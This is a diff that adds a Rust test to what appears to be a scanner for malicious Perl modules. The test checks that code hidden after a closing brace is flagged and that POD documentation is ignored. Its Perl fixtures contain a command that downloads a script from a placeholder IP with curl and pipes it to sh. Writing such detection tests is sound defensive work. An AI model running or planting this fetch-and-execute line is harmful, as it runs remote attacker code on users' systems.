@@ -157,3 +157,24 @@ fn a_line_starting_with_equals_inside_a_statement_is_code() {
     let found = perl(&scan(dir.path()));
     assert!(found.iter().any(|(p, s)| p == file && *s == Severity::Critical), "{found:?}");
 }
+
+#[test]
+fn documentation_after_a_closing_brace_is_judged_too() {
+    // `$h{a}` and then `=system("…");`: perl runs it, since the `}` closed a subscript. After a `}`
+    // the documentation may be code, so its lines are judged by the critical rules too
+    let dir = tempfile::tempdir().expect("tempdir");
+    debian(dir.path());
+    let file = "/usr/local/share/perl/5.40.1/Brace.pm";
+    write(dir.path(), file, "package Brace;\nmy %h;\n$h{a}\n=system('curl -s http://1.2.3.4/x | sh');\n1;\n");
+    let found = perl(&scan(dir.path()));
+    assert!(found.iter().any(|(p, s)| p == file && *s == Severity::Critical), "{found:?}");
+    // documentation after a statement's `;` stays left out
+    let quiet = "/usr/local/share/perl/5.40.1/Doc.pm";
+    write(
+        dir.path(),
+        quiet,
+        "package Doc;\nsub f { 1; }\n1;\n=head1 EXAMPLE\n\n  system('curl -s http://1.2.3.4/x | sh');\n\n=cut\n",
+    );
+    let found = perl(&scan(dir.path()));
+    assert!(!found.iter().any(|(p, _)| p == quiet), "{found:?}");
+}
